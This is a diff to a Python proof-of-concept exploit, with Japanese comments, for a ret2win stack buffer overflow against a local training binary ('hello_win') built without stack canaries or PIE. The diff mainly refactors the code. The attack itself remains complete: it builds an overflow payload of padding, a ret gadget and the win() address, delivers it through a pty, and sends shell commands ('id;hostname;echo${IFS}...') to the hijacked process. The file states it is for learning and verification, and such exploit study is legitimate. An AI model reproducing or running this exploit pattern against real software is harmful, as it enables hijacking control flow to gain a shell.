@@ -1,10 +1,4 @@
-"""exploit_win.py の段階。"""
-from .common import *  # noqa: F401,F403
-
-from . import marker as stage_marker
-# -*- coding: utf-8 -*-
-"""
-hello_win ("ret2win" バックドア関数パターン) に対する PoC。
+"""hello_win ("ret2win" バックドア関数パターン) に対する PoC（exploit_win.py の段階）。
 
 対象: cc -fno-stack-protector -no-pie -O0 -g -o hello_win hello_win.c
       （カナリア無効・PIE 無効。win() のアドレスが固定で分かる前提）
@@ -18,12 +12,14 @@ saved RIP の手前に ret ガジェットを 1 つ挟んで整列を合わせ�
 
 学習・検証目的のみ。
 """
+from .common import *
+
+from . import marker as stage_marker
 
 
 
 
 BIN = "hello_win"
-OFFSET = 264
 
 
 
@@ -37,25 +33,28 @@ def main():
     log.info("win = %#x, ret = %#x", win, ret)
 
     payload = flat_arch(b"A" * OFFSET, p64(ret), p64(win))
-    assert not any(b in b"\t\n\x0b\x0c\r " for b in payload), "win/ret に空白バイト"
+    assert not any(b in WS for b in payload), "win/ret に空白バイト"
 
-    m, s = pty.openpty()
-    set_tty_canonical(s)   # ^D を EOF として使う（raw だと read が 0 を返さない）
-    p = subprocess.Popen(argv(BIN), stdin=s, stdout=s, stderr=s, close_fds=True)
+    master_fd, slave_fd = pty.openpty()
+    set_tty_canonical(slave_fd)   # ^D を EOF として使う（raw だと read が 0 を返さない）
+    p = subprocess.Popen(argv(BIN), stdin=slave_fd, stdout=slave_fd, stderr=slave_fd, close_fds=True)
     # 親は slave を持たない。持ち続けると子が死んでも master に EOF/EIO が来ず、
     # read_for が自分のタイムアウトまで待ってしまう（実測: 子の死後 180 秒 blocked）。
-    os.close(s)
-    os.write(m, payload)
-    time.sleep(0.1)
-    os.write(m, b"\x04")          # payload を scanf に渡す
-    time.sleep(0.1)
-    read_for(m, 0.2)
-    os.write(m, b"\x04")          # EOF → main ret → ret → win()
-    time.sleep(0.3)
-    os.write(m, f"id;hostname;echo${{IFS}}{stage_marker(7)}${{IFS}}OK\n".encode())
-    time.sleep(0.4)
-    out = read_for(m, 0.6)
-    reap(p); os.close(m)
+    os.close(slave_fd)
+    try:
+        os.write(master_fd, payload)
+        time.sleep(0.1)
+        os.write(master_fd, b"\x04")    # payload を scanf に渡す
+        time.sleep(0.1)
+        read_for(master_fd, 0.2)
+        os.write(master_fd, b"\x04")    # EOF → main ret → ret → win()
+        time.sleep(0.3)
+        os.write(master_fd, f"id;hostname;echo${{IFS}}{stage_marker(7)}${{IFS}}OK\n".encode())
+        time.sleep(0.4)
+        out = read_for(master_fd, 0.6)
+    finally:
+        reap(p)
+        os.close(master_fd)
 
     body = out.decode(errors="replace")
     # "PWNED_RET2WIN" は win() （C 側）の出力なので台帳の外。段階の判定は台帳の marker で見る。
